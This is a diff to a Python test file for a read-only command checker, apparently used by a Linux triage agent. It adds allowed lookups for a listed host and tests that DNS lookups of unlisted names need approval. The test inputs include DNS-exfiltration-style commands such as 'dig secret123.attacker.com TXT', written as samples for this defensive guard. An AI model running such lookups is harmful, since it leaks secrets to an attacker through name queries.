@@ -155,7 +155,7 @@ ALLOWED = [
     "journalctl -u nginx -n 50", "journalctl -p err -b", "journalctl --since=today -p err --no-pager", "journalctl -b -p err | tail -n 30",
     "journalctl -u ssh | grep -i fail", "dmesg -T | tail -n 40", "dmesg --level=err,warn", "smartctl -H /dev/sda",
     "smartctl -a /dev/nvme0n1", "ip -br a", "ip route", "ss -tulpn", "cat /etc/resolv.conf", "cat /proc/meminfo", "resolvectl status",
-    "nslookup example.com", "dig example.com A", "getent hosts example.com", "ping -c 3 10.0.0.1", "top -bn1 | head -n 15",
+    "nslookup example.com", "dig example.com A", "getent hosts example.com", "ping -c 3 10.0.0.1", "ping -c 2 nas.local", "dig NAS.local A", "nslookup 10.0.0.1 nas.local", "top -bn1 | head -n 15",
     "du -sh /var/log", "du -h --max-depth=1 /var", "journalctl --disk-usage", "mount", "date",
 ]
 REFUSED = {
@@ -183,9 +183,14 @@ REFUSED = {
     "an option value that is another option": ["journalctl -u -f", "journalctl -n -f", "journalctl -u nginx -u ssh", "systemctl status -f"],
 }
 for _good in ALLOWED:
-    if not rro.is_read_only(_good):
+    if not rro.is_read_only(_good, ["nas.local"]):
         print("  not allowed:", repr(_good))
-check("every listed diagnostic command is allowed", all(rro.is_read_only(c) for c in ALLOWED))
+check("every listed diagnostic command is allowed", all(rro.is_read_only(c, ["nas.local"]) for c in ALLOWED))
+# Lookups send their name to a name server, so a name that is not an IP, in notes.md or example.com asks (#193).
+for _c in ["dig secret123.attacker.com TXT", "nslookup secret.attacker.com", "getent hosts a.b.c", "ping -c 1 x.attacker.com",
+           "nslookup 10.0.0.1 attacker.com", "dig example.com.attacker.com", "dig nas.local.attacker.com A"]:
+    check(f"a lookup of an unlisted name asks: {_c}", not rro.is_read_only(_c, ["nas.local"]) and not rro.is_read_only(_c))
+check("a lookup of an IP runs without a notes.md entry", rro.is_read_only("ping -c 1 192.168.1.1") and rro.is_read_only("dig 1.1.1.1 A"))
 # The shipped triage skill must work in a scheduled run, where anything off the list is declined (#124).
 SKILL = (Path(__file__).parent.parent / "skills" / "linux-triage.md").read_text()
 STEPS = SKILL.split("Rules:")[0]
